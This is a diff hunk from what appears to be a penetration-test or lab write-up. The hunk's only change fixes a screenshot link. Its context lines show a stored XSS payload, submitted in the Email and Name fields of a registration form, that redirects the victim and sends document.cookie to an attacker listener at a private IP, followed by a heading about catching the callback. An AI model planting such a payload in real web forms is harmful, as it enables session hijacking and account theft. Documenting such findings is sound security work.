@@ -199,7 +199,7 @@ The following payload was submitted in the **Email** and **Name** fields of the 
 <script>window.location='http://192.168.132.44:9001/?'+document.cookie;</script>
 ```
 
-![Registration form with XSS payload in Email and Name fields](screenshots/Screenshot 2026-11-30 153716.png)
+![Registration form with XSS payload in Email and Name fields](screenshots/Screenshot%202026-11-30%20153716.png)
 
 ### 4.2 Listener Catches the Callback
 
